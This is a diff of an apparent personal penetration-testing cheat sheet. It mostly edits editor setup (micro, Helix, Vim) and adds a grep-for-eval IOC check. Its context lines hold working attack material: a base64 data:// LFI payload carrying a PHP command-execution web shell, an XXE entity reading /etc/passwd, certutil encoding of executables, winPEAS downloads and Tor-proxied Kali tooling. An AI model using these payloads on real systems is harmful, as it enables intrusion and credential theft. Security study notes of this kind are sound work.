@@ -26,7 +26,6 @@ sudo ifconfig en0 ether  <MAC address>
 
 # Kali terminal setup (podman, docker)
 apt install proxychains4 torsocks nmap metasploit-framework sqlmap links neovim tor curl golang fish
-torsocks fish
 proxychains -q fish
 curl https://www.get-my-ip.info/api/ip
 
@@ -35,36 +34,11 @@ apt install micro git bash-completion
 
 Config in ~/.config/micro/settings.json
 {
-    "colorscheme": "dracula-tc",
+    "colorscheme": "simple",
     "lsp.autocompleteDetails": true,
     "lsp.ignoreMessages": "E501",
     "lsp.server": "python=pylsp"
 }
-
-# Helix editor setup
-flatpak remote-add --if-not-exists flathub https://flathub.org/repo/flathub.flatpakrepo
-flatpak remote-add --if-not-exists --subset=verified flathub-verified https://flathub.org/repo/flathub.flatpakrepo
-flatpak install flathub com.helix_editor.Helix
-echo "alias hx='flatpak run com.helix_editor.Helix'" >> ~/.profile
-
-sudo snap install helix --classic
-
-# Editor language config
-apt install python3-pylsp
-
-cat ~/.config/helix/languages.toml
-[[language]]
-name = "python"
-
-[language-server.pylsp.config.pylsp.plugins]
-flake8 = {enabled = true}
-autopep8 = {enabled = true}
-mccabe = {enabled = true}
-pycodestyle = {enabled = true, ignore = ["E501"]}
-pyflakes = {enabled = true}
-pylint = {enabled = true}
-yapf = {enabled = true}
-ruff = { enabled = true}
 
 # Linux User Rights (linux, user, rights):
 Owner - Group - Other
@@ -164,6 +138,9 @@ https://raw.githubusercontent.com/carlospolop/PEASS-ng/master/winPEAS/winPEASbat
 # Certutil (windows, certutil)
 certutil -encode tool.exe app.txt
 certutil -decode app.txt tool.exe
+
+# Windows VIM
+winget install Vim.Vim
 
 # LinPeas (linpeas, linux, priv)
 Download:
@@ -828,3 +805,6 @@ data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWyJjbWQiXSk7ID8%2BCg%3D%3D&cmd=
 # XXE (XML external entities):
 In XML:
 <!DOCTYPE root [<!ENTITY read SYSTEM 'file:///etc/passwd'>]>
+
+# IOCs (ioc, indicator of compromise)
+grep -Rian "eval(" .
